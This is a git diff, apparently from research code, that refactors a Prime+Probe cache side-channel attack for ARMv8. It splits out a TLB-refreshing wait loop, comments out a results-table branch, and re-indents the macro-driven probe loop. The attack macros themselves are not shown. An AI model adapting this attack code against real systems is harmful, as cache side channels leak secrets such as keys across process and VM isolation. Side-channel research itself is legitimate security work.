@@ -63,10 +63,13 @@ void init_attack(std::vector<size_t> victim_list){
     }
   }
   //noisy set are 0,1,2,3
-  if(cache_quiet_result){
-    res=PpResult_table_init(RES_SIZE,silent_set.data(),silent_set.size(),PP_TRUE,ta);
-    printf("attack inited. res[%li]\n",RES_SIZE);
-  }else{
+  //if(cache_quiet_result){
+  //  res=PpResult_table_init(RES_SIZE,silent_set.data(),silent_set.size(),PP_TRUE,ta);
+  //  printf("attack inited. res[%li]\n",RES_SIZE);
+  //}
+}
+
+void attack_wait_loop(){
     printf("attack inited. waiting for signal while refreshing TLB, res[%li]\n",RES_SIZE);
     size_t i=0;
     while(!USR_READY){
@@ -75,7 +78,6 @@ void init_attack(std::vector<size_t> victim_list){
         if(i>=res_array.size())i=0;
     }
   }
-}
 size_t last_i=0;
 void attack_loop(){
     arm_v8_timing_init();
@@ -99,29 +101,30 @@ void attack_loop(){
     register size_t i=0;
     //main loop
     while(i<RES_SIZE){
-        asm volatile("attack_core_loop:");
-    switch (i%reg_victim_count)
-    {
-    PRIME_PROBE_case(0,res_it);
-    PRIME_PROBE_case(1,res_it);
-    PRIME_PROBE_case(2,res_it);
-    PRIME_PROBE_case(3,res_it);
-    PRIME_PROBE_case(4,res_it);
-    PRIME_PROBE_case(5,res_it);
-    PRIME_PROBE_case(6,res_it);
-    PRIME_PROBE_case(7,res_it);
-    PRIME_PROBE_case(8,res_it);
-    PRIME_PROBE_case(9,res_it);
-    default:
-        break;
-    }
-    i++;
-    if(reg_cache_quiet_result)
-        res_it=res_it->next;
-    else
-        res_it=&res_array[i];
-    if(USR_FINISH)break;
-  }
+              asm volatile("attack_core_loop:");
+          switch (i%reg_victim_count)
+          {
+          PRIME_PROBE_case(0,res_it);
+          PRIME_PROBE_case(1,res_it);
+          PRIME_PROBE_case(2,res_it);
+          PRIME_PROBE_case(3,res_it);
+          PRIME_PROBE_case(4,res_it);
+          PRIME_PROBE_case(5,res_it);
+          PRIME_PROBE_case(6,res_it);
+          PRIME_PROBE_case(7,res_it);
+          PRIME_PROBE_case(8,res_it);
+          PRIME_PROBE_case(9,res_it);
+          default:
+              break;
+          }
+          i++;
+          if(reg_cache_quiet_result)
+              res_it=res_it->next;
+          else
+              res_it=&res_array[i];
+          if(USR_FINISH)break;
+        }
+  asm volatile("attack_core_end:");
   last_i=i;
 }
 
